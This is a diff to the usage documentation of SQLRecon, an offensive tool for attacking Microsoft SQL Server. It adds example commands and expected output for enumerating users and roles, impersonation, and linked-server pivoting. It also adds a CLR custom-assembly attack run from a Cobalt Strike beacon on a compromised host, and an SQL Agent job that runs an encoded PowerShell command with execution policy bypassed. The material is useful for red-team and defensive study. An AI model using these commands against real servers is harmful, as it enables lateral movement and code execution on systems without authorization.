@@ -35,7 +35,7 @@ LastLogon:     12/01/0423 14:20:24
 ```
 # Authentication
 ## Using Windows credentials
-`SQLRecon.exe -a Windows -s SQL01 -d master -m whoami`
+`SQLRecon.exe -a Windows -s SQL01 -d AdventureWorksLT2019 -m whoami`
 
 Expected output:
 ```
@@ -47,7 +47,24 @@ guest
 
 [+] Roles:
 User is a member of public role
+User is NOT a member of testing-roles-123 role
+User is NOT a member of db_owner role
+User is NOT a member of db_accessadmin role
+User is NOT a member of db_securityadmin role
+User is NOT a member of db_ddladmin role
+User is NOT a member of db_backupoperator role
+User is NOT a member of db_datareader role
+User is NOT a member of db_datawriter role
+User is NOT a member of db_denydatareader role
+User is NOT a member of db_denydatawriter role
 User is NOT a member of sysadmin role
+User is NOT a member of setupadmin role
+User is NOT a member of serveradmin role
+User is NOT a member of securityadmin role
+User is NOT a member of processadmin role
+User is NOT a member of diskadmin role
+User is NOT a member of dbcreator role
+User is NOT a member of bulkadmin role
 ```
 
 ## Using Local credentials
@@ -98,6 +115,20 @@ IsSysAdmin:             Yes
 ActiveSessions:         1
 ```
 
+## users
+
+`SQLRecon.exe -a Windows -s sql01 -m users`
+
+Expected output:
+```
+[+] Users in the master database on sql01:
+
+username | create_date | modify_date | type | authentication_type | 
+--------------------------------------------------------------------
+dbo | 4/8/2003 9:10:19 AM | 4/8/2003 9:10:19 AM | SQL_USER | INSTANCE | 
+guest | 4/8/2003 9:10:19 AM | 4/8/2003 9:10:19 AM | SQL_USER | NONE |
+```
+
 ## query
 
 `SQLRecon.exe -a Windows -s SQL01 -d master -m query -o "select @@version;"`
@@ -129,7 +160,24 @@ guest
 
 [+] Roles:
 User is a member of public role
+User is NOT a member of testing-roles-123 role
+User is NOT a member of db_owner role
+User is NOT a member of db_accessadmin role
+User is NOT a member of db_securityadmin role
+User is NOT a member of db_ddladmin role
+User is NOT a member of db_backupoperator role
+User is NOT a member of db_datareader role
+User is NOT a member of db_datawriter role
+User is NOT a member of db_denydatareader role
+User is NOT a member of db_denydatawriter role
 User is NOT a member of sysadmin role
+User is NOT a member of setupadmin role
+User is NOT a member of serveradmin role
+User is NOT a member of securityadmin role
+User is NOT a member of processadmin role
+User is NOT a member of diskadmin role
+User is NOT a member of dbcreator role
+User is NOT a member of bulkadmin role
 ```
 
 ## databases
@@ -404,7 +452,39 @@ dbo
 
 [+] Roles:
 User is a member of public role
+User is NOT a member of db_owner role
+User is NOT a member of db_accessadmin role
+User is NOT a member of db_securityadmin role
+User is NOT a member of db_ddladmin role
+User is NOT a member of db_backupoperator role
+User is NOT a member of db_datareader role
+User is NOT a member of db_datawriter role
+User is NOT a member of db_denydatareader role
+User is NOT a member of db_denydatawriter role
 User is a member of sysadmin role
+User is a member of setupadmin role
+User is a member of serveradmin role
+User is a member of securityadmin role
+User is a member of processadmin role
+User is a member of diskadmin role
+User is a member of dbcreator role
+User is a member of bulkadmin role
+```
+
+## iusers
+
+`SQLRecon.exe -a Windows -s sql02 -m iusers -i sa`
+
+Expected output:
+```
+[+] Getting users in the master database on sql02 as sa:
+
+username | create_date | modify_date | type | authentication_type | 
+--------------------------------------------------------------------
+##MS_AgentSigningCertificate## | 11/1/2022 11:32:19 AM | 11/1/2022 11:32:19 AM | CERTIFICATE_MAPPED_USER | NONE | 
+##MS_PolicyEventProcessingLogin## | 11/1/2022 11:32:17 AM | 11/1/2022 11:32:17 AM | SQL_USER | INSTANCE | 
+dbo | 4/8/2003 9:10:19 AM | 4/8/2003 9:10:19 AM | SQL_USER | INSTANCE | 
+guest | 4/8/2003 9:10:19 AM | 4/8/2003 9:10:19 AM | SQL_USER | NONE |
 ```
 
 ## iquery
@@ -604,7 +684,7 @@ SQL02\SQLEXPRESS |
 
 Expected output:
 ```
-[+] Determining user permissions on SQL02 via sql01:
+[+] Determining user permissions on sql02 via sql01:
 
 [+] Logged in as:
 sa
@@ -614,7 +694,38 @@ dbo
 
 [+] Roles:
 User is a member of public role
+User is NOT a member of db_owner role
+User is NOT a member of db_accessadmin role
+User is NOT a member of db_securityadmin role
+User is NOT a member of db_ddladmin role
+User is NOT a member of db_backupoperator role
+User is NOT a member of db_datareader role
+User is NOT a member of db_datawriter role
+User is NOT a member of db_denydatareader role
+User is NOT a member of db_denydatawriter role
 User is a member of sysadmin role
+User is a member of setupadmin role
+User is a member of serveradmin role
+User is a member of securityadmin role
+User is a member of processadmin role
+User is a member of diskadmin role
+User is a member of dbcreator role
+User is a member of bulkadmin role
+```
+
+## lusers
+`SQLRecon.exe -a Windows -s sql01 -m lusers -l sql02`
+
+Expected output:
+```
+[+] Users in the master database on sql02 via sql01: 
+
+username | create_date | modify_date | type | authentication_type | 
+--------------------------------------------------------------------
+##MS_AgentSigningCertificate## | 11/1/2022 11:32:19 AM | 11/1/2022 11:32:19 AM | CERTIFICATE_MAPPED_USER | NONE | 
+##MS_PolicyEventProcessingLogin## | 11/1/2022 11:32:17 AM | 11/1/2022 11:32:17 AM | SQL_USER | INSTANCE | 
+dbo | 4/8/2003 9:10:19 AM | 4/8/2003 9:10:19 AM | SQL_USER | INSTANCE | 
+guest | 4/8/2003 9:10:19 AM | 4/8/2003 9:10:19 AM | SQL_USER | NONE |
 ```
 
 ## ldatabases
@@ -770,6 +881,36 @@ Expected output:
 SUCCESS: Disabled CLR
 ```
 
+## lclr
+
+Please note that the DLL has to reside on the compromised host. For example, if you are using a C2 framework like Cobalt Strike, you will need to:
+- Upload hollow.dll to the system you have a beacon on
+- Then use inline-ExecuteAssembly or execute-assembly to specify the location of the DLL on disk
+- You can then delete the DLL after the command has run
+
+Please refer to [sql.cs](https://gist.github.com/skahwah/c92a8ce41f529f40c14715c91b8f90ce) or [hollow.cs](https://gist.github.com/skahwah/a585e176e4a5cf319b0c759637f5c410) to see how to build a custom DLL that is compatible with SQL CLR attacks.
+
+`SQLRecon.exe -a Windows -s sql01 -m lclr -l sql02 -o C:\Users\jsmith\Desktop\sql.dll -f CustomFunctionName`
+
+Expected output:
+```
+[+] Performing CLR custom assembly attack on sql02 via sql01:
+
+[+] C:\Users\jsmith\Desktop\sql.dll is 3584 bytes, this will take a minute ...
+
+[!] Hash already exists in sp_add_trusted_assembly. Deleting it before moving forward.
+
+[+] SUCCESS: Added SHA-512 hash for C:\Users\jsmith\Desktop\sql.dll to sp_add_trusted_assembly.
+
+[+] Loading DLL into stored procedure 'CustomFunctionName'
+
+[+] SUCCESS: Added [TOvaOrnf].[StoredProcedures].[CustomFunctionName]
+
+[+] Executing DLL ...
+
+[+] Cleaning up. Deleting DLL, stored procedure and hash from sp_add_trusted_assembly.
+```
+
 ## lagentstatus
 
 `SQLRecon.exe -a Windows -s SQL02 -d master -m lagentstatus -l SQL03`
@@ -785,4 +926,20 @@ Expected output:
 job_id | name | enabled | date_created | date_modified |
 ---------------------------------------------------------
 0b2cc596-983a-44a4-85fd-722256c10242 | syspolicy_purge_history | 1 | 3/29/2022 2:24:59 PM | 3/29/2022 2:25:00 PM |
+```
+
+## lagentcmd
+`SQLRecon.exe -a Windows -s sql02 -m lagentcmd -l sql03 -o "powershell -exec bypass -nop -E SQBFAF..."`
+
+Expected output:
+```
+[+] Executing  'powershell -exec bypass -nop -E SQBFAF...' on sql03 via sql02
+
+[+] Setting job_name to: VblHhxJN
+
+[+] Setting step_name to: qrkpLLfM
+
+[+] Executing Job and waiting for 5 seconds ...
+
+SUCCESS: Deleting job
 ```
